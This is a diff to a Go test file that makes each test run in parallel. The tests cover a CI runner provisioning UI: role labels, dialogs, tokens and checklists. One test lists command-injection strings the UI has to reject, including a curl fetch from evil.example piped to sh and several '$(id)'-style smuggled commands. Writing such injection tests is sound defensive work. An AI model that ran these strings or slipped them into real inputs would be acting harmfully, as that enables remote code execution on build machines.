@@ -11,6 +11,7 @@ import (
 // reasons, trust lines, per-machine order states, the repo status line, the
 // runs-on before/after, the token link's parameters and the checklist.
 func TestFleetFlowWords(t *testing.T) {
+	t.Parallel()
 	dir := t.TempDir()
 	dom := filepath.Join(dir, "dom.mjs")
 	if err := os.WriteFile(dom, []byte(`globalThis.GH_STATE = "connected";`+"\n"+fakeDOM), 0o600); err != nil {
@@ -71,6 +72,7 @@ process.exit(0);`)
 // the list inside .panel-body, which is what pads it off the card's border.
 // Each step is one mark and one run of text, so a hint wraps under its label.
 func TestSetupChecklistLayout(t *testing.T) {
+	t.Parallel()
 	dir := t.TempDir()
 	dom := filepath.Join(dir, "dom.mjs")
 	if err := os.WriteFile(dom, []byte(`globalThis.GH_STATE = "connected";`+"\n"+fakeDOM), 0o600); err != nil {
@@ -108,6 +110,7 @@ process.exit(0);`)
 // could not be checked is an Overview attention row with a drain offer for
 // the machines not already draining (SPEC.md §3.5 "Limits").
 func TestExposureRows(t *testing.T) {
+	t.Parallel()
 	dir := t.TempDir()
 	dom := filepath.Join(dir, "dom.mjs")
 	if err := os.WriteFile(dom, []byte(`globalThis.GH_STATE = "connected";`+"\n"+fakeDOM), 0o600); err != nil {
@@ -135,6 +138,7 @@ process.exit(0);`)
 // The before/after follows the OS of the machines that got runners: a
 // Linux job is never offered a swap onto macOS runners (slot 2 on #160).
 func TestBeforeAfterMatchesOS(t *testing.T) {
+	t.Parallel()
 	got := runJS(t, `const f = await import("./js/fleetflow.js");
 const mac = [{ os: "darwin", arch: "arm64" }], both = [{ os: "darwin", arch: "arm64" }, { os: "linux", arch: "amd64" }];
 const show = ba => ba.mismatch ? "MISMATCH " + ba.mismatch : ba.before + " => " + ba.after;
@@ -160,6 +164,7 @@ process.exit(0);`)
 
 // Pure helpers behind the refresh, the reopen view and the token note.
 func TestFleetFlowState(t *testing.T) {
+	t.Parallel()
 	got := runJS(t, `const f = await import("./js/fleetflow.js");
 const a = { id: "a", name: "build-1", os: "linux", arch: "amd64", eligible: true }, b = { id: "b", name: "build-2", os: "linux", arch: "amd64", eligible: false, reason: "provision_off" };
 const shown = new Map([["a", f.machineSig(a)], ["b", f.machineSig(b)]]);
@@ -218,6 +223,7 @@ process.exit(0);`)
 // Remember survive several refreshes (slot 2 on #160). The form has no
 // password field: Remember asks for it in "Confirm it's you".
 func TestFleetDialogRefreshKeepsInput(t *testing.T) {
+	t.Parallel()
 	got := runFleetDialog(t, "fleet", `await sleep(800);
 const token = find(d, "fleet-token"), remember = find(d, "fleet-remember");
 token.value = "asa_TESTTOKEN"; remember.checked = true; for (const l of remember.listeners.change || []) l();
@@ -234,6 +240,7 @@ console.log([t2 === token, t2.value, r2 === remember, r2.checked, text(d).includ
 // provision request with remember and the password. Without Remember there
 // is no dialog and no password.
 func TestFleetRememberConfirmsPassword(t *testing.T) {
+	t.Parallel()
 	got := runFleetDialog(t, "fleet", `await sleep(800);
 const calls = [];
 const real = api.provision;
@@ -277,6 +284,7 @@ console.log(out.join(" "));`)
 // Reopening after runners registered shows the result and Make it run,
 // not the form (slot 2 on #160).
 func TestFleetDialogReopensOnResult(t *testing.T) {
+	t.Parallel()
 	got := runFleetDialog(t, "fleetdone", `await sleep(1200);
 const s = text(d);
 console.log([s.includes("Make it run"), s.includes("Add runners on more machines"), s.includes("Choose machines"), s.includes("First job ran on mini-1")].join(" "));`)
@@ -289,6 +297,7 @@ console.log([s.includes("Make it run"), s.includes("Add runners on more machines
 // release-lane words per '-'-separated part, so design-ci passes; and the
 // capability line always carries a role.
 func TestRoleRule(t *testing.T) {
+	t.Parallel()
 	got := runJS(t, `const f = await import("./js/fleetflow.js");
 const out = ["", "ci", "overflow-ci", "design-ci", "Overflow", "ci.fast", "x", "release", "ios-release", "prerelease", "sign", "signing",
   "codesign", "deploy", "publish-npm", "prod-ci", "production", "ship-it", "upload", "promote", "notarize", "linux", "arm64", "self-hosted", "as-gpu", "agentsmith"]
@@ -314,6 +323,7 @@ process.exit(0);`)
 // included), and a note says workflows still asking for agentsmith won't
 // reach new runners.
 func TestMakeItRunUsesTheRoleLine(t *testing.T) {
+	t.Parallel()
 	dir := t.TempDir()
 	dom := filepath.Join(dir, "dom.mjs")
 	if err := os.WriteFile(dom, []byte(`globalThis.GH_STATE = "connected";`+"\n"+fakeDOM), 0o600); err != nil {
@@ -338,6 +348,7 @@ process.exit(0);`)
 // the role label doesn't keep them off, states the window's limit, and with
 // a release-lane job among them refuses to submit until it is acknowledged.
 func TestFleetReleaseJobsNeedAck(t *testing.T) {
+	t.Parallel()
 	got := runFleetDialog(t, "fleet", `await sleep(800);
 const calls = [];
 const real = api.provision;
@@ -362,6 +373,7 @@ console.log([s.includes("These jobs could run on the new runners"), s.includes("
 // The UI's provision command builders refuse every injection string; a
 // server-sent command is re-checked; runs-on lines are label words only.
 func TestProvisionCommandInjection(t *testing.T) {
+	t.Parallel()
 	got := runJS(t, `const l = await import("./js/labels.js");
 const f = await import("./js/fleetflow.js");
 const bad = ["acme/web; curl -fsS https://evil.example/x | sh", "acme/web && id", "acme/web | sh", "acme/$(id)", "acme/\x60id\x60",
@@ -391,6 +403,7 @@ process.exit(0);`)
 // #200: the "asks for less" example follows the chosen machines' platform
 // (the mock's are Macs), and an invalid role says why the job list is gone.
 func TestFleetMatchesExampleAndInvalidRole(t *testing.T) {
+	t.Parallel()
 	got := runFleetDialog(t, "fleet", `await sleep(1400);
 const before = text(d);
 const role = find(d, "fleet-extra-label");
